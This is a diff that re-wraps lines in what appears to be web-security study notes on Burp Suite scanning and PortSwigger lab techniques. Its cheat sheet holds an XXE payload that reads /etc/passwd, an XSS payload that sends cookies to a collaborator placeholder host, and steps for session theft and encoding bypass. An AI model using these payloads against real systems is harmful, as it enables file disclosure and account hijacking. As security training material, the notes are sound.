@@ -23,7 +23,8 @@
 
 ### Scan Selected Insertion Point
 
-**When to Use:** Non-standard data structures (colon-separated, pipe-delimited, JSON-in-cookie)
+**When to Use:** Non-standard data structures (colon-separated, pipe-delimited,
+JSON-in-cookie)
 
 **How:**
 
@@ -183,21 +184,28 @@ URL, HTML, Base64, Hex, etc.
 
 ## One-Liner Cheat Sheet
 
-**XXE (XInclude):** `<foo xmlns:xi="http://www.w3.org/2001/XInclude"><xi:include parse="text" href="file:///etc/passwd"/></foo>`
+**XXE (XInclude):** `<foo xmlns:xi="http://www.w3.org/2001/XInclude"><xi:include
+parse="text" href="file:///etc/passwd"/></foo>`
 
-**Cookie XSS exfiltration:** `<script>location='https://COLLAB/?c='+document.cookie</script>`
+**Cookie XSS exfiltration:**
+`<script>location='https://COLLAB/?c='+document.cookie</script>`
 
-**Non-standard data:** Login → observe `user:token` cookie → scan username insertion point → exploit XSS → steal session
+**Non-standard data:** Login → observe `user:token` cookie → scan username
+insertion point → exploit XSS → steal session
 
-**General workflow:** Recon → Hypothesize → Test (SQLi, XSS, Access Control) → Exploit
+**General workflow:** Recon → Hypothesize → Test (SQLi, XSS, Access Control) →
+Exploit
 
-**Encoding Bypass:** Try single encoding → double encoding → XML/HTML entities → Unicode → CHAR()
+**Encoding Bypass:** Try single encoding → double encoding → XML/HTML entities →
+Unicode → CHAR()
 
-**Scanner priority:** Targeted scan (specific request) > Scan selected insertion point (custom location) > Full scan (avoid)
+**Scanner priority:** Targeted scan (specific request) > Scan selected insertion
+point (custom location) > Full scan (avoid)
 
 ---
 
 ## Reference URLs
 
 - **Burp Suite docs:** <https://portswigger.net/web-security/essential-skills>
-- **OWASP Testing Guide:** <https://owasp.org/www-project-web-security-testing-guide/>
+- **OWASP Testing Guide:**
+  <https://owasp.org/www-project-web-security-testing-guide/>
